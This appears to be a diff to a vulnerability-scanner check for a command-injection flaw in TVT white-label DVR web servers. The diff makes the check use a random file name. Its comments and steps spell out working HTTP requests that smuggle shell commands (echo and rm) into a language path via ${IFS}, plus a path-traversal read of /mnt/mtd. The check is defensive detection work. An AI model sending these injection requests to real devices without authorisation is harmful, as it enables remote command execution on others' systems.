@@ -6,17 +6,17 @@
 # directory can be read back with a path traversal request.
 #
 # This feed RUNS A COMMAND that writes a file on the target, so it is tagged `destructive` and only
-# runs when the scan request sets allow_destructive: true. The file (`test`, holding a number) is
+# runs when the scan request sets allow_destructive: true. The file (random name, holding a number) is
 # removed again by a second injected `rm` request. Its name is random, so no existing file is overwritten
 # or removed. The recorders are TVT white-label firmware (TD-2004TS-CL and others), ports 81 and 82.
 #
 # Detection (QoD 97):
 #   1. GET / must answer with "Server: Cross Web Server".
-#   2. GET /language/Swedish${IFS}&&echo${IFS}$((a*b))>FILE&&tar${IFS}/string.js must answer
+#   2. GET /language/Swedish${IFS}&&echo${IFS}$((a*b))><name>&&tar${IFS}/string.js must answer
 #      "Cross couldn't find this file" (the source holds a*b, never the product).
-#   3. GET /../../../../../../../mnt/mtd/FILE (raw, verbatim) must return exactly the product the shell
+#   3. GET /../../../../../../../mnt/mtd/<name> (raw, verbatim) must return exactly the product the shell
 #      computed: proof that the injected command ran.
-#   4. GET /language/Swedish${IFS}&&rm${IFS}FILE&&tar${IFS}/string.js deletes the file.
+#   4. GET /language/Swedish${IFS}&&rm${IFS}<name>&&tar${IFS}/string.js deletes the file.
 #
 # Better than the NASL (2016/gb_multiple_cctv_dvr_remote_code_exec_vuln.nasl): the shell computes a
 # per-run product instead of echoing the constant 1, so a server that serves a static "1" file or
@@ -113,7 +113,7 @@ steps:
     action: tcp_connect
     port: "{{port}}"
     condition: "injected == true"
-    send: "GET /language/Swedish${IFS}&&rm${IFS}FILE&&tar${IFS}/string.js HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    send: "GET /language/Swedish${IFS}&&rm${IFS}{{m.f}}&&tar${IFS}/string.js HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
     timeout_secs: 10
     store_as: cl
 
